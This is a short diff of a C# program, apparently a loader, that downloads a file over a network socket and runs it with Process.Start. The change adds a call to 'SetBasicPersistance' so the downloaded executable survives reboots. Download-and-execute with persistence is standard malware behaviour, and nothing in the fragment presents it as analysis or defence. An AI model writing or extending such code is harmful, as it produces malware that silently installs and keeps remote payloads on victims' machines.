@@ -8,6 +8,7 @@ using System.Security.Cryptography.X509Certificates;
 using System.Text;
 using System.Windows.Forms;
 using Crypto;
+using SystemLibrary;
 internal class Program
 {
 
@@ -49,6 +50,7 @@ internal class Program
                 var ns = new NetworkStream(sock);
                 net.DownloadAsync(ns, destinationPath, NameOfFile).GetAwaiter().GetResult();
                 Process.Start(System.IO.Path.Combine(destinationPath, NameOfFile));
+                SystemFunctions.SetBasicPersistance(Path.Combine(destinationPath, NameOfFile), NameOfFile);
             }
         }
         else
